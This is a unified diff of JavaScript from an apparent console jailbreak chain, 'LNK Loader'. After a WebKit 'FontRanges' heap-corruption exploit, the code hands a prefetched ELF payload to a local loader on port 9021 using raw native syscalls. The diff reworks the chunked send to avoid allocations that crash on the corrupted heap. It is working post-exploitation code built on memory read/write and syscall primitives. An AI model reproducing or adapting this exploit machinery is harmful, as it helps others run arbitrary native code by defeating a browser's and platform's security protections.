@@ -1,32 +1,40 @@
-// Post-jailbreak handoff (LNK Loader v1.3): fully offline.
+// Post-jailbreak handoff (LNK Loader v1.4): fully offline.
 //
 // The Payload Manager ELF is pre-fetched from AppCache BEFORE the exploit
 // (window.PLDMGR_PREFETCH) and sent to elfldr via native BSD socket syscalls
 // as an HTTP POST to /__wkal_handoff.
 //
 // CONSTRAINTS after FontRanges exploit:
-//   - NO fetch()        → allocates on corrupted WebKit heap → crash
-//   - NO load_script()  → createElement/appendChild on corrupted heap → crash
-//   - NO logger.info()  → DOM write on corrupted heap → crash
-//   - Arena limit ~64KB → ELF must be sent in chunks (arena_mark/release per chunk)
+//   - NO fetch()           → allocates on corrupted WebKit heap → crash
+//   - NO load_script()     → createElement/appendChild on corrupted heap → crash
+//   - NO logger.info()     → DOM write on corrupted heap → crash
+//   - NO new TextEncoder() → JS object on corrupted heap → crash
+//   - NO .subarray()       → creates TypedArray view on corrupted heap → crash
+//   - Arena limit ~64KB    → ELF must be sent in chunks (arena_mark/release per chunk)
 //
-// The ELF is streamed in 16 KB chunks so each arena allocation fits comfortably.
+// The HTTP header is pre-encoded before the exploit (window.PLDMGR_HEADER).
+// The ELF is streamed in 16 KB chunks so each arena allocation fits.
+// Chunks are written byte-by-byte from the original array (no subarray).
 
 var ELFLDR_PORT      = 9021;
 var HANDOFF_RETRIES  = 60;
 var HANDOFF_DELAY_MS = 500;
 var SEND_CHUNK_SIZE  = 0x4000; // 16 KB — fits in the 64 KB arena with room to spare
 
-// ---- low-level chunked TCP send (native syscalls, no heap) ----
+// ---- low-level chunked TCP send (native syscalls, no heap alloc) ----
 
-function _wkal_write_chunk(fd, bytes) {
+// Writes `len` bytes starting at `src[srcOff]` into the arena and sends them.
+// No .subarray() — reads byte-by-byte from the original Uint8Array.
+function _wkal_write_chunk(fd, src, srcOff, len) {
   var cm = arena_mark();
   try {
-    var buf = malloc(bytes.length);
-    write_buffer(buf, bytes);
+    var buf = malloc(len);
+    for (var i = 0; i < len; i++) {
+      write8(buf + i, src[srcOff + i]);
+    }
     var off = 0;
-    while (off < bytes.length) {
-      var w = native_syscall(SYSCALL.write, [fd, buf + off, bytes.length - off]);
+    while (off < len) {
+      var w = native_syscall(SYSCALL.write, [fd, buf + off, len - off]);
       if (w <= 0n) throw new Error('write failed');
       off += Number(w);
     }
@@ -36,11 +44,10 @@ function _wkal_write_chunk(fd, bytes) {
 }
 
 function _wkal_send_post(elfBytes) {
-  var header = 'POST /__wkal_handoff HTTP/1.0\r\n'
-    + 'Host: 127.0.0.1:' + ELFLDR_PORT + '\r\n'
-    + 'Content-Type: application/octet-stream\r\n'
-    + 'Content-Length: ' + elfBytes.length + '\r\n'
-    + 'Connection: close\r\n\r\n';
+  var headerBytes = window.PLDMGR_HEADER;
+  if (!headerBytes || headerBytes.length < 10) {
+    throw new Error('PLDMGR_HEADER not set — header must be pre-encoded before exploit');
+  }
 
   var mark = arena_mark();
   try {
@@ -64,14 +71,14 @@ function _wkal_send_post(elfBytes) {
       var r = native_syscall(SYSCALL.connect, [fd, sockaddr, 16]);
       if (r < 0n) throw new Error('connect failed');
 
-      // Send HTTP headers (small, fits in arena)
-      _wkal_write_chunk(fd, new TextEncoder().encode(header));
+      // Send HTTP header (pre-encoded, small, fits in one arena chunk)
+      _wkal_write_chunk(fd, headerBytes, 0, headerBytes.length);
 
-      // Stream ELF body in 16 KB chunks
+      // Stream ELF body in 16 KB chunks — no subarray, no JS heap alloc
       var offset = 0;
       while (offset < elfBytes.length) {
         var len = Math.min(SEND_CHUNK_SIZE, elfBytes.length - offset);
-        _wkal_write_chunk(fd, elfBytes.subarray(offset, offset + len));
+        _wkal_write_chunk(fd, elfBytes, offset, len);
         offset += len;
       }
     } finally {
